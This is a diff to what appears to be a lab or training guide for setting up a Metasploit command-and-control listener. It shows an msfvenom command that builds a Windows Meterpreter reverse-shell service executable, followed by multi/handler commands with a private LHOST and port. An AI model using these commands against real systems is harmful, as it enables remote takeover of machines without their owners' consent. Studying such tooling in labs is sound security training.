@@ -129,30 +129,45 @@ msfvenom -p windows/meterpreter/reverse_tcp LHOST=IP LPORT=PORT -f exe-service >
 ````
 ## Setup c2 Listener using Metasploit
 ### On Kali, set up a Metasploit listener.
-1. Get the IP of the Kali workstations
+1. Launch msfconsole
 * Type:
 ````
 msfconsole -q
 ````
-* Then type the commands below:
 
+2. Then type the commands below:
 ````
-use payload windows/meterpreter/reverse_tcp
+use exploit/multi/handler
+````
+##### The prompt will show: msf exploit(multi/handler) >
+````
+set payload windows/meterpreter/reverse_tcp
 ````
 
 ````
 show options
 ````
+##### (USE IT, IT'S AWESOME!! /\\/ show options is not imperative, but good command to run to know what you can configure or what the default options are for the payload)
 
 ````
-set LHOST IP_OF_KALI
+set LHOST 10.0.17.25
 ````
 
 ````
-set LPORT PORT_OF_THE_RAT
+set LPORT 1023
 ````
 
 ````
 exploit -j
 ````
 
+2. Outpout of exploit -j:
+<img width="718" height="575" alt="image" src="https://github.com/user-attachments/assets/7e471954-a864-4d80-905c-7462c10f1c45" />
+
+3. My handler is up and waiting. I can double check it's still alive anytime with the command. Should display 0:
+```
+jobs
+````
+
+* Output:
+<img width="721" height="212" alt="image" src="https://github.com/user-attachments/assets/837f092f-cb4c-430c-8e58-148ea17a034c" />
